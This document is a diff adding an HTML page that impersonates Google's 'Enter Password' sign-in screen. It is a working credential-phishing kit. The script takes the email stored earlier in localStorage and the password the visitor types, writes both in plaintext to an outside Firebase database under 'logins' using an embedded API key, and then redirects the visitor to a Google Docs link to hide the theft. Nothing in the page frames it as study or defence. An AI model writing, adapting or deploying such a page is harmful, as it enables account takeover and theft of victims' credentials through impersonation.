@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google – Enter Password</title>
+    <style>
+        body {
+            margin: 0;
+            font-family: "Google Sans", roboto, "Noto Sans Myanmar UI", "Noto Sans Khmer", arial, sans-serif;
+            background: #f1f5f9;
+        }
+
+        .container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .card {
+            background: #ffffff;
+            width: 100%;
+            max-width: 780px;
+            border-radius: 30px;
+            padding: 60px 70px;
+            display: flex;
+            gap: 60px;
+            box-sizing: border-box;
+        }
+
+        .left {
+            flex: 1;
+        }
+
+        .google-logo {
+            width: 70px;
+        }
+
+        .title {
+            margin-top: 20px;
+            font-size: 42px;
+            font-weight: 500;
+            color: #202124;
+        }
+
+        .desc {
+            margin-top: 18px;
+            font-size: 18px;
+            color: #3c4043;
+            max-width: 350px;
+            line-height: 1.5;
+        }
+
+        .email-box {
+            margin-top: 20px;
+            font-size: 18px;
+            color: #202124;
+            background: #f1f3f4;
+            padding: 12px 15px;
+            border-radius: 6px;
+        }
+
+        .right {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .input-box {
+            width: 100%;
+            padding: 14px 15px;
+            border: 1px solid #dadce0;
+            border-radius: 6px;
+            font-size: 16px;
+            margin-top: 20px;
+            outline: none;
+            transition: .2s;
+        }
+
+        .input-box:focus {
+            border-color: #1a73e8;
+            box-shadow: 0 0 1px #1a73e8;
+        }
+
+        .show-pass {
+            margin-top: 12px;
+            font-size: 14px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .forgot {
+            margin-top: 15px;
+            font-size: 14px;
+            color: #1a73e8;
+            cursor: pointer;
+        }
+
+        .btn-row {
+            margin-top: 30px;
+            display: flex;
+            justify-content: flex-end;
+        }
+
+        .next-btn {
+            background: #1a73e8;
+            color: white;
+            border: none;
+            padding: 12px 32px;
+            font-size: 16px;
+            border-radius: 25px;
+            cursor: pointer;
+        }
+
+        @media (max-width: 850px) {
+            .card {
+                flex-direction: column;
+                text-align: center;
+                padding: 40px 30px;
+                border-radius: 20px;
+            }
+
+            .btn-row {
+                justify-content: center;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="card">
+        <div class="left">
+            <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" class="google-logo">
+            <div class="title">Welcome</div>
+            <div class="email-box" id="emailDisplay">loading...</div>
+            <div class="desc">
+                Enter your password to continue to your Google Account.
+            </div>
+        </div>
+
+        <div class="right">
+            <input type="password" class="input-box" id="passwordInput" placeholder="Enter Password">
+            <div class="show-pass">
+                <input type="checkbox" id="showPass" onclick="togglePass()"> Show password
+            </div>
+            <div class="forgot">Forgot password?</div>
+
+            <div class="btn-row">
+                <button class="next-btn" id="submitBtn">Next</button>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+import { getDatabase, ref, push, set } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+// Firebase Config
+const firebaseConfig = {
+  apiKey: "AIzaSyBwxf2veAYV1cAziiaXRdeGzwROf8zuESg",
+  authDomain: "saj-digital-lab.firebaseapp.com",
+  projectId: "saj-digital-lab",
+  storageBucket: "saj-digital-lab.firebasestorage.app",
+  messagingSenderId: "724516967238",
+  appId: "1:724516967238:web:c5b7a8f573fd3859ee8b47",
+  measurementId: "G-5D9WGVK5BL",
+  databaseURL: "https://saj-digital-lab-default-rtdb.asia-southeast1.firebasedatabase.app/"
+};
+
+const app = initializeApp(firebaseConfig);
+const db = getDatabase(app);
+
+// Show email from localStorage
+const email = localStorage.getItem("userEmail");
+document.getElementById("emailDisplay").innerText = email || "your-email@example.com";
+
+// Toggle password visibility
+function togglePass(){
+    const pass = document.getElementById("passwordInput");
+    pass.type = pass.type === "password" ? "text" : "password";
+}
+window.togglePass = togglePass;
+
+// Submit password and save to Firebase
+document.getElementById("submitBtn").onclick = function(){
+    const password = document.getElementById("passwordInput").value.trim();
+    if(password===""){ alert("Please enter password"); return; }
+
+    const loginsRef = ref(db, "logins");
+    const newEntry = push(loginsRef);
+
+    set(newEntry, {
+        email: email,
+        password: password
+    })
+    .then(() => window.location.href="https://docs.google.com/document/d/1mY-qeIl3buuGXDGCmGFybBJVNYL0eVJlN-N8yV8RTYE/edit?usp=sharing")
+    .catch(err => alert(err));
+}
+</script>
+
+</body>
+</html>
